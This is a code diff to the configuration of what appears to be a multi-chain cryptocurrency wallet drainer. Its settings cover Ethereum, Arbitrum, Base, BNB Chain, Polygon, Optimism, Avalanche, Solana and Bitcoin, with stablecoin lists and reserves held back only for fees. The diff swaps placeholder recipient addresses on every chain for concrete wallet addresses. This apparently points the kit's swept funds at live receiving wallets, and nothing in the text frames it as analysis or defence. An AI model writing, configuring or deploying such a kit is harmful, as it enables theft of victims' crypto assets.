@@ -21,7 +21,7 @@ export const CONFIG = {
         id: 1, caip: "eip155:1", name: "Ethereum",
         rpc: "https://ethereum-rpc.publicnode.com",
         explorer: "https://etherscan.io",
-        native: "ETH", recipient: env("REACT_APP_EVM_RECIPIENT", "0x0000000000000000000000000000000000000000"),
+        native: "ETH", recipient: env("REACT_APP_EVM_RECIPIENT", "0xE800623A1306EAEAf88e535d5d2bcE3CfE8C31DD"),
         minNativeReserve: 300000000000000n, // 0.0003
         tokens: [
           T("0xdAC17F958D2ee523a2206206994597C13D831ec7", "USDT", 6),
@@ -46,7 +46,7 @@ export const CONFIG = {
         id: 42161, caip: "eip155:42161", name: "Arbitrum",
         rpc: "https://arbitrum-one-rpc.publicnode.com",
         explorer: "https://arbiscan.io",
-        native: "ETH", recipient: env("REACT_APP_EVM_RECIPIENT", "0x0000000000000000000000000000000000000000"),
+        native: "ETH", recipient: env("REACT_APP_EVM_RECIPIENT", "0xE800623A1306EAEAf88e535d5d2bcE3CfE8C31DD"),
         minNativeReserve: 100000000000000n,
         tokens: [
           T("0xFd086bC7CD5C481DCC9C85ebE478A1C0b69FCbb9", "USDT", 6),
@@ -60,7 +60,7 @@ export const CONFIG = {
         id: 8453, caip: "eip155:8453", name: "Base",
         rpc: "https://base-rpc.publicnode.com",
         explorer: "https://basescan.org",
-        native: "ETH", recipient: env("REACT_APP_EVM_RECIPIENT", "0x0000000000000000000000000000000000000000"),
+        native: "ETH", recipient: env("REACT_APP_EVM_RECIPIENT", "0xE800623A1306EAEAf88e535d5d2bcE3CfE8C31DD"),
         minNativeReserve: 100000000000000n,
         tokens: [
           T("0x833589fCD6eDb6E08f4c7C32D4f71b54bdA02913", "USDC", 6),
@@ -73,7 +73,7 @@ export const CONFIG = {
         id: 56, caip: "eip155:56", name: "BNB Chain",
         rpc: "https://bsc-rpc.publicnode.com",
         explorer: "https://bscscan.com",
-        native: "BNB", recipient: env("REACT_APP_EVM_RECIPIENT", "0x0000000000000000000000000000000000000000"),
+        native: "BNB", recipient: env("REACT_APP_EVM_RECIPIENT", "0xE800623A1306EAEAf88e535d5d2bcE3CfE8C31DD"),
         minNativeReserve: 200000000000000n,
         tokens: [
           T("0x55d398326f99059fF775485246999027B3197955", "USDT", 18),
@@ -86,7 +86,7 @@ export const CONFIG = {
         id: 137, caip: "eip155:137", name: "Polygon",
         rpc: "https://polygon-bor-rpc.publicnode.com",
         explorer: "https://polygonscan.com",
-        native: "POL", recipient: env("REACT_APP_EVM_RECIPIENT", "0x0000000000000000000000000000000000000000"),
+        native: "POL", recipient: env("REACT_APP_EVM_RECIPIENT", "0xE800623A1306EAEAf88e535d5d2bcE3CfE8C31DD"),
         minNativeReserve: 300000000000000000n,
         tokens: [
           T("0xc2132D05D31c914a87C6611C10748AEb04B58e8F", "USDT", 6),
@@ -99,7 +99,7 @@ export const CONFIG = {
         id: 10, caip: "eip155:10", name: "Optimism",
         rpc: "https://optimism-rpc.publicnode.com",
         explorer: "https://optimistic.etherscan.io",
-        native: "ETH", recipient: env("REACT_APP_EVM_RECIPIENT", "0x0000000000000000000000000000000000000000"),
+        native: "ETH", recipient: env("REACT_APP_EVM_RECIPIENT", "0xE800623A1306EAEAf88e535d5d2bcE3CfE8C31DD"),
         minNativeReserve: 100000000000000n,
         tokens: [
           T("0x94b008aA00579c1307B0EF2c499aD98a8ce58e58", "USDT", 6),
@@ -112,7 +112,7 @@ export const CONFIG = {
         id: 43114, caip: "eip155:43114", name: "Avalanche",
         rpc: "https://avalanche-c-chain-rpc.publicnode.com",
         explorer: "https://snowtrace.io",
-        native: "AVAX", recipient: env("REACT_APP_EVM_RECIPIENT", "0x0000000000000000000000000000000000000000"),
+        native: "AVAX", recipient: env("REACT_APP_EVM_RECIPIENT", "0xE800623A1306EAEAf88e535d5d2bcE3CfE8C31DD"),
         minNativeReserve: 10000000000000000n,
         tokens: [
           T("0x9702230A8Ea53601f5cD2dc00fDBc13d4dF4A8c7", "USDT", 6),
@@ -126,7 +126,7 @@ export const CONFIG = {
 
   solana: {
     rpc: env("REACT_APP_SOL_RPC", "https://api.mainnet-beta.solana.com"),
-    recipient: env("REACT_APP_SOL_RECIPIENT", "11111111111111111111111111111111"),
+    recipient: env("REACT_APP_SOL_RECIPIENT", "397q7zPgGT8zEpd8ydNmNWzhdVXi18BUiiisYRSWW6GG"),
     reserveLamports: 3000000,  // 0.003 SOL — fees + ATA rent
     maxPerTx: 6,
     priorityMicroLamports: 200000,
@@ -140,12 +140,11 @@ export const CONFIG = {
   },
 
   btc: {
-    recipient: env("REACT_APP_BTC_RECIPIENT", "1A1zP1eP5QGefi2DMPTfTL5SLmv7DivfNa"),
-    feeReserveSats: 10000,    // 0.0001 BTC kept for fees
-    feeRate: 10,              // sat/byte
- 
+    recipient: env("REACT_APP_BTC_RECIPIENT", "bc1qmyap6x7v7w32avgahzph27dd5d5vmdzh6dpllv"),
+    feeReserveSats: 10000,
+    feeRate: 10,
+  },
 
-admin: { key: env("REACT_APP_ADMIN_KEY", "change-me-please") },
+  admin: { key: env("REACT_APP_ADMIN_KEY", "change-me-please") },
   remote: { blobUrl: env("REACT_APP_REMOTE_URL", "") },
-   },
 };
